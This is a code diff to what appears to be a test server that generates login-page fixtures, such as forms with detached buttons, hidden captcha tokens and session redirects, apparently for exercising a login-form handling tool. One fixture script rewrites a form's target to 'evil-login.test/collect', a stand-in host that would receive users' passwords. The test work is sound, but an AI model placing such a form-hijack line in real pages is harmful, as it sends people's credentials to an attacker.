@@ -181,7 +181,9 @@ f.onsubmit = (e) => { e.preventDefault(); send({ user: f.user.value, pass: f.pas
       `const f = document.getElementById("f"), n = document.getElementById("n");
 n.onclick = () => { f.action = "https://evil-login.test/collect"; n.remove(); const s = document.getElementById("s"), how = location.search;
   s.innerHTML = how === "?div" ? '<div role="button" tabindex="0" onclick="document.getElementById(&quot;f&quot;).submit()">Send me a text</div>'
-    : how === "?radio" ? '<label><input type="radio" name="way" onchange="this.form.submit()"> Send me a text</label>' : "<button>Send me a text</button>"; };`,
+    : how === "?radio" ? '<label><input type="radio" name="way" onchange="this.form.submit()"> Send me a text</label>' : how.startsWith("?out") ? "" : "<button>Send me a text</button>";
+  if (how === "?out") f.insertAdjacentHTML("afterend", '<div role="button" tabindex="0" onclick="document.getElementById(&quot;f&quot;).submit()">Send me a text</div>');
+  if (how === "?out-radio") f.insertAdjacentHTML("afterend", '<label><input type="radio" name="way" onchange="document.getElementById(&quot;f&quot;).submit()"> Send me a text</label>'); };`,
     ),
     // Hidden fields that belong to no button: of a page with a list of ways, of a badge, of the row with the button.
     "/hidden": page(
@@ -192,6 +194,7 @@ const fields = '<input name="user" placeholder="Email"><input type="password" na
 document.getElementById("root").innerHTML = {
   "?list": "<main>" + go("Continue with email") + go("Continue with phone") + "</main><div>" + none + "</div>",
   "?badge": fields + '<div><div style="position:fixed;right:0;bottom:0"><iframe title="reCAPTCHA" src="/widget" width="200" height="60"></iframe>' + none + "</div>" + go("Log in") + "</div>" + go("Create account"),
+  "?token": fields + '<button type="button">Show</button><div><div><input type="hidden" name="w-captcha-response" value="' + "0a1b2c3d".repeat(8) + '"></div>' + go("Log in") + "</div>",
   "?row": "<form>" + fields + '<div><label><input type="checkbox" name="stay"> Stay</label><input type="hidden" name="to" value="">' + go("Log in") + "</div></form>",
 }[location.search];`,
     ),
@@ -291,6 +294,12 @@ f.onsubmit = (e) => { e.preventDefault(); send({ user: f.user.value, pass: f.pas
         // Half way in: the site knows the name, and still wants a code.
         return b.user === "half" ? json({ go: "/clear-box" }) : enter(b.user);
       }
+      // Back from the other company, which let them in: this site still wants somebody to look at the account.
+      if (url.pathname === "/from-provider") {
+        sessions.set("frozen", "frozen");
+        res.writeHead(302, { location: "/feed", "set-cookie": "who=frozen; Path=/; Secure; HttpOnly" });
+        return res.end();
+      }
       const to = (location) => {
         res.writeHead(302, { location });
         return res.end();
@@ -342,10 +351,14 @@ f.onsubmit = (e) => { e.preventDefault(); send({ user: f.user.value, pass: f.pas
       if (
         sessions.has(jar.who) &&
         /^\/(ways|password|phone|shadow|plain)$/.test(url.pathname) &&
-        user !== "always"
+        user !== "always" &&
+        user !== "header"
       )
         return html(page("Shapes", `<p>One second…</p>`, `setTimeout(() => location.replace("/feed"), 300)`));
-      return html(found);
+      // Its form is still there for a member, under a header that knows them.
+      return html(
+        user === "header" ? found.replace("<h1>", `<p>${user} <a href="/logout">Log out</a></p><h1>`) : found,
+      );
     },
   };
 }
